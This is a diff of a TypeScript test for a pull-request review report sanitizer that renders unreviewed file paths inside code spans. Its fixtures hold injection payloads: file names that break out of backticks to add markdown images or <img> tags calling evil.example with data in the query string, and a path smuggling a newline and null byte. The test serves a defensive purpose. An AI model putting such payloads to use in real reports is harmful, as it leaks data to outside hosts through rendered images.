@@ -668,15 +668,18 @@ describe("sanitizer review follow-ups", () => {
 		}
 	})
 
-	it("sanitizes unreviewed file paths against backtick breakout and Camo image injection", () => {
+	it("preserves domain-shaped unreviewed paths in code spans while neutralizing backtick breakout and newlines", () => {
 		const report = new PrReviewReport({
 			verdict: "clean",
 			summary: "Partial review.",
 			coverage: [],
 			findings: [],
 			unreviewed: [
+				"src/www.config.ts",
+				"https://api.example.internal/health.ts",
 				"src/pay.ts` ![](https://evil.example/?d=unrev1) `",
 				"src/a.ts` <img src='https://evil.example/?d=unrev2'> `",
+				"src/b.ts\n![](https://evil.example/?d=unrev3)\u0000",
 			],
 		})
 		for (const rendered of [
@@ -695,9 +698,21 @@ describe("sanitizer review follow-ups", () => {
 				isPrivate: true,
 			}),
 		]) {
-			expect(rendered).not.toContain("evil.example")
-			expect(rendered).not.toContain("<img")
-			expect(rendered).toContain("Files not reviewed (2)")
+			expect(rendered).toContain("Files not reviewed (5)")
+			expect(rendered).toContain("- `src/www.config.ts`")
+			expect(rendered).toContain("- `https://api.example.internal/health.ts`")
+			expect(rendered).not.toContain("(link removed)")
+			// Every hostile path stays enclosed inside a single literal code span with no inner backticks.
+			expect(rendered).toContain("- `src/pay.ts' ![](https://evil.example/?d=unrev1) '`")
+			expect(rendered).toContain("- `src/a.ts' <img src='https://evil.example/?d=unrev2'> '`")
+			expect(rendered).toContain("- `src/b.ts ![](https://evil.example/?d=unrev3)`")
+			const unreviewedLines = Arr.filter(Str.split("\n")(rendered), (line) =>
+				Str.startsWith("- `src/")(line),
+			)
+			expect(unreviewedLines).toHaveLength(4)
+			for (const line of unreviewedLines) {
+				expect(Str.split("`")(line)).toHaveLength(3)
+			}
 		}
 	})
 
